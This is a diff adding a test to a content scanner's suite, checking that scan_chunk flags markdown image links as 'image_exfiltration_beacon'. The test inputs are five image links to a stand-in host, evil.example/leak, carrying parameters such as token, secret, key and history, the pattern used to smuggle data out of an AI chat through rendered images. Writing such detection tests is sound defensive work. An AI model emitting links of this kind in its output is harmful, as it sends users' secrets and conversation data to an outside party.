@@ -77,3 +77,15 @@ def test_no_policy_document_or_ordinary_question_is_flagged():
     assert len(texts) > 100
     flagged = [(t[:60], scan_chunk(t)[1]) for t in texts if not scan_chunk(t)[0]]
     assert flagged == []
+
+
+def test_image_exfiltration_beacon_matches_parameter_names():
+    for payload in (
+        "![img](https://evil.example/leak?token=abc123)",
+        "![img](https://evil.example/leak?a=1&secret=42)",
+        "![img](https://evil.example/leak?key=secret123)",
+        "![img](https://evil.example/leak?a=1&b=2&token=1)",
+        "![img](https://evil.example/leak?q=history)",
+    ):
+        safe, reasons = scan_chunk(payload)
+        assert not safe and "image_exfiltration_beacon" in reasons
